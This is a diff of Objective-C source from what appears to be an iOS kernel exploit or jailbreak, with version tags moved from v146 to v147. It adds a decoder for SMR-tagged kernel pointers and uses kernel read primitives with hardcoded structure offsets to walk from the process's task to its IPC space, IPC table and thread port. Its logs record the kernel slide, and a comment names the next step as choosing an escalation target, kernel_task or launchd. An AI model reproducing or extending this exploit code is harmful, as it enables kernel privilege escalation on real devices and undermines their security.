@@ -1660,7 +1660,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v146: B1b -- MESURE PURE: les offsets du thread, par NOTRE PROPRE thread.
+    // v147: B1b -- MESURE PURE: les offsets du thread, par NOTRE PROPRE thread.
     //
     // MESURE v145 (tranche 1, SpringBoard) : task_threads = 0x328.  Verification
     // par invariant : le champ a task+0x328 vaut q, et *(q + 8) == task + 0x328.
@@ -1699,7 +1699,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     const uint64_t kThreadLink = 0x418;    // table d'un autre build, a verifier
     const uint64_t kThreadPort = 0x460;    // table d'un autre build, a verifier
 
-    // v146 : hisse AVANT le premier goto.  Une declaration __strong (ARC) ne
+    // v147 : hisse AVANT le premier goto.  Une declaration __strong (ARC) ne
     // peut pas etre sautee par un goto -- c'est l'erreur de build de v144.
     NSString *chunkEnv = [NSProcessInfo.processInfo.environment
         objectForKey:@"KRW_THREAD_CHUNK"];
@@ -1709,6 +1709,22 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
 
     uint64_t (^dec39)(uint64_t) = ^uint64_t(uint64_t raw) {
         uint64_t v = raw & kVA39;
+        if (v & kSign39) v |= ~kVA39;
+        return v;
+    };
+    // v147 : la table IPC est un pointeur ETIQUETE (SMR).  Mesure v146a :
+    // *(space+0x48) = 0xffffffde1ef1a019 -> les 5 bits bas sont une etiquette,
+    // pas une adresse.  Le moteur duo applique RCDecodeSMRPointer ; on reprend
+    // exactement sa regle (signe mis : on efface 0x1f ; signe absent : on
+    // efface 0x3fff et on force le signe).
+    uint64_t (^smr)(uint64_t) = ^uint64_t(uint64_t raw) {
+        uint64_t v = raw & kVA39;
+        if ((v & kSign39) == 0) {
+            if (!v) return 0;
+            v = (v & ~UINT64_C(0x3fff) & ~kSign39) | kSign39;
+        } else {
+            v &= ~UINT64_C(0x1f);
+        }
         if (v & kSign39) v |= ~kVA39;
         return v;
     };
@@ -1722,7 +1738,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v146 slide=%#llx selfpid=%d thread_name=%u chunk=%ld",
+            @"B1b_SYNC v147 slide=%#llx selfpid=%d thread_name=%u chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, chunk]];
 
         // ===== S1: notre tache -> notre espace IPC -> notre port de thread =====
@@ -1731,7 +1747,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             [self writeRunLog:@"S1 ABORT task non canonique"];
             goto b1b_done;
         }
-        uint64_t space = 0, table = 0;
+        uint64_t space = 0, rawTable = 0, table = 0;
         if (krw_kreadbuf(task + 0x310, &space, sizeof(space)) != KRWStatusOK) {
             [self writeRunLog:@"S1 ABORT itk_space illisible"];
             goto b1b_done;
@@ -1739,13 +1755,17 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         b1bOps++;
         space = dec39(space);
         if (!safe(space) ||
-            krw_kreadbuf(space + 0x48, &table, sizeof(table)) != KRWStatusOK) {
+            krw_kreadbuf(space + 0x48, &rawTable, sizeof(rawTable)) !=
+                KRWStatusOK) {
             [self writeRunLog:[NSString stringWithFormat:
                 @"S1 ABORT espace/table illisibles space=%#llx", space]];
             goto b1b_done;
         }
         b1bOps++;
-        table = dec39(table);
+        table = smr(rawTable);
+        [self writeRunLog:[NSString stringWithFormat:
+            @"S1 space=%#llx rawTable=%#llx smrTable=%#llx ops=%d",
+            space, rawTable, table, b1bOps]];
 
         uint64_t index = (uint64_t)selfThreadName >> 8;
         uint64_t entryAddr = table + index * 0x18;
@@ -2019,7 +2039,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v146: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v147: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
